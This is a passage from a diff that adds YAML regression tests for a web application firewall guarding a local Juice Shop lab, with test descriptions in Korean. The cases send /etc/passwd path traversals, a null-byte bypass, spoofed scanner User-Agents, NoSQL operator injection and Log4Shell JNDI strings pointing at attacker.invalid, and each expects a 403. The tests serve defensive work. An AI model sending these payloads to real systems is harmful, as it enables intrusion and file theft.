+      - "attack"
+      - "traversal"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "GET"
+          uri: "/ftp/package.json.bak%2500.md"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            X-DefenseLoop-Test-Id: "attack-0039"
+        output:
+          status: 403
+  - test_id: 40
+    desc: "경로 조작: /assets/..%2f..%2f..%2fetc%2fpasswd"
+    tags:
+      - "attack"
+      - "traversal"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "GET"
+          uri: "/assets/..%2f..%2f..%2fetc%2fpasswd"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            X-DefenseLoop-Test-Id: "attack-0040"
+        output:
+          status: 403
+  - test_id: 41
+    desc: "경로 조작: /%2e%2e/%2e%2e/%2e%2e/etc/passwd"
+    tags:
+      - "attack"
+      - "traversal"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "GET"
+          uri: "/%2e%2e/%2e%2e/%2e%2e/etc/passwd"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            X-DefenseLoop-Test-Id: "attack-0041"
+        output:
+          status: 403
+  - test_id: 42
+    desc: "경로 조작: /rest/products/search?q=..%2f..%2f..%2f..%2fetc%2fpasswd"
+    tags:
+      - "attack"
+      - "traversal"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "GET"
+          uri: "/rest/products/search?q=..%2f..%2f..%2f..%2fetc%2fpasswd"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            X-DefenseLoop-Test-Id: "attack-0042"
+        output:
+          status: 403
+  - test_id: 43
+    desc: "스캐너 User-Agent: sqlmap/1.8.2#stable (https://sqlmap.org)"
+    tags:
+      - "attack"
+      - "scanner"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "GET"
+          uri: "/"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "sqlmap/1.8.2#stable (https://sqlmap.org)"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            X-DefenseLoop-Test-Id: "attack-0043"
+        output:
+          status: 403
+  - test_id: 44
+    desc: "스캐너 User-Agent: Mozilla/5.00 (Nikto/2.5.0) (Evasions:None) (Test:000003)"
+    tags:
+      - "attack"
+      - "scanner"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "GET"
+          uri: "/"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.00 (Nikto/2.5.0) (Evasions:None) (Test:000003)"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            X-DefenseLoop-Test-Id: "attack-0044"
+        output:
+          status: 403
+  - test_id: 45
+    desc: "스캐너 User-Agent: Nmap Scripting Engine; https://nmap.org/book/nse.html"
+    tags:
+      - "attack"
+      - "scanner"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "GET"
+          uri: "/"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Nmap Scripting Engine; https://nmap.org/book/nse.html"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            X-DefenseLoop-Test-Id: "attack-0045"
+        output:
+          status: 403
+  - test_id: 46
+    desc: "JNDI 조회 문자열(검색): ${jndi:ldap://attacker.invalid/a}"
+    tags:
+      - "attack"
+      - "jndi"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "GET"
+          uri: "/rest/products/search?q=%24%7Bjndi%3Aldap%3A%2F%2Fattacker.invalid%2Fa%7D"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            X-DefenseLoop-Test-Id: "attack-0046"
+        output:
+          status: 403
+  - test_id: 47
+    desc: "JNDI 조회 문자열(헤더): ${jndi:ldap://attacker.invalid/a}"
+    tags:
+      - "attack"
+      - "jndi"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "GET"
+          uri: "/"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            X-Api-Version: "${jndi:ldap://attacker.invalid/a}"
+            X-DefenseLoop-Test-Id: "attack-0047"
+        output:
+          status: 403
+  - test_id: 48
+    desc: "NoSQL 연산자 주입(리뷰 수정)"
+    tags:
+      - "attack"
+      - "nosqli"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "PATCH"
+          uri: "/rest/products/reviews"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            X-DefenseLoop-Test-Id: "attack-0048"
+            Content-Type: "application/json"
+          data: "{\"id\":{\"$ne\":-1},\"message\":\"NoSQL Injection!\"}"
+        output:
+          status: 403
